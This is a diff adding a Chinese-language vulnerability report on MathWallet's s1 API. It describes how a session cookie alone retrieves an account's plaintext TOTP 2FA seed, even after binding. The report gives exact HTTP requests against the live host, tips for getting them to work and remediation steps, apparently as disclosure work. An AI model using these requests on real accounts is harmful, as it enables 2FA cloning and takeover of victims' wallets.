@@ -1,0 +1,88 @@
+# MathWallet s1 apiSecurity/googleAuthBind：仅凭会话读取 2FA 种子（已绑定后仍下发）
+
+## 结论
+`POST /index.php/apiSecurity/googleAuthBind/x.php?v=1.0` 仅以 `PHPSESSID` 判断账号身份，
+**空 body 即返回该账号 Google Authenticator（TOTP）的明文种子**，且账号已完成 2FA 绑定后
+仍重复下发同一活跃种子。无需口令、短信/邮箱码、原 TOTP 二次确认。
+
+影响：持有会话者（例如经 :80 明文链路截获、且登录后不轮换 Cookie）可离线克隆受害者 2FA；
+改密后第二因子仍有效；对未绑定 2FA 的账号可抢先绑定，形成持久化账号接管。
+
+## 前置
+- 一个有效 `PHPSESSID`（目标账号的会话即可）
+- 无需 accessToken、无需 UA / 浏览器上下文
+
+## 复现步骤
+
+### 1) 会话有效性确认
+```
+GET /index.php/apiVpos/mine/x.php?v=1.0&lang=en HTTP/1.1
+Host: s1.mathwallet.org
+Cookie: PHPSESSID=<SID>
+```
+→ `200`，body 中 `data.account.address` 存在即会话有效。
+
+### 2) 读取 2FA 种子（空 body）
+```
+POST /index.php/apiSecurity/googleAuthBind/x.php?v=1.0 HTTP/1.1
+Host: s1.mathwallet.org
+Cookie: PHPSESSID=<SID>
+Content-Length: 0
+```
+→
+```json
+{"success":true,"data":{"secret":"<16位大写Base32>"},"message":""}
+```
+判据：`data.secret` 为 16 字符 Base32（A-Z2-7），Base32 解码后 10 字节，即 TOTP 种子。
+该 secret 与账号此前绑定成功时使用的一致 → 是**活跃绑定的种子**，不是一次性初始化值。
+
+### 3) 本地算 TOTP 并回提，证明可克隆
+按 TOTP（HMAC-SHA1，30 秒步长，6 位）用 `data.secret` 计算当前码：
+```
+POST /index.php/apiSecurity/googleAuthBind/x.php?v=1.0 HTTP/1.1
+Host: s1.mathwallet.org
+Cookie: PHPSESSID=<SID>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+code=<6位TOTP>
+```
+→ `HTTP 200 {"success":true,"data":[],"message":""}`
+
+判别对照（证明不是无条件放行）：
+```
+code=000000  →  {"success":false,"data":[],"message":"验证失败"}
+```
+
+### 4) 逐账号核对
+用另一个自控账号的 `PHPSESSID` 调同一接口 → 返回与其账号对应的不同 secret，
+说明下发按会话身份逐账号进行，而非固定/共享值。
+
+## 判据汇总
+| 观察 | 含义 |
+|---|---|
+| 空 body + 仅 Cookie → 200 且含 `data.secret` | 会话即可取种子 |
+| secret 与历史绑定成功时相同 | 绑定后仍下发（核心缺陷） |
+| 泄露 secret 算出的 TOTP 被接受 | 可离线克隆 2FA |
+| 错误 TOTP → `验证失败` | 成功属真实校验，非无条件放行 |
+| 不同账号 secret 不同 | 按会话逐账号泄露 |
+
+## 失败时的常见原因
+- `PHPSESSID` 已失效/被轮换 → 重新登录取新会话。
+- 空 POST 未写 `Content-Length: 0`，被中间件改写成 GET → 显式带上。
+- DNS 污染 / 代理分流导致连到别的网关 → 用 `--resolve` 或裸 CONNECT+TLS 固定
+  `s1.mathwallet.org` 源站。
+- 账号 `googleAuthStatus=false` 时返回的是待绑定种子，同样可用于抢先绑定，
+  不要误判为"无 2FA 所以无害"。
+
+## 关联
+- 会话来源：:80 明文受理登录链 + `PHPSESSID` 缺 `Secure` 且登录后不轮换
+  （同库条目 `mathwallet-s1-cleartext-http-phpsessid-no-secure-session-rep`）。
+- 上游敏感流程：云钱包提现的第二因子即 Google Authenticator（cloud 网关停服期间风险潜伏，
+  恢复后立即生效）。
+
+## 修复建议
+1. 已绑定状态严禁再次下发 secret；初始化 secret 只在一次性绑定会话中生成且用后即废。
+2. 查看/重置 2FA 必须要求原 TOTP 或口令/邮箱/短信二次确认，并审计。
+3. Cookie 加 `Secure; SameSite`，登录后轮换 session id。
+4. 2FA 密钥服务端加密存储（KMS/HSM），禁止任何读取接口返回明文种子。
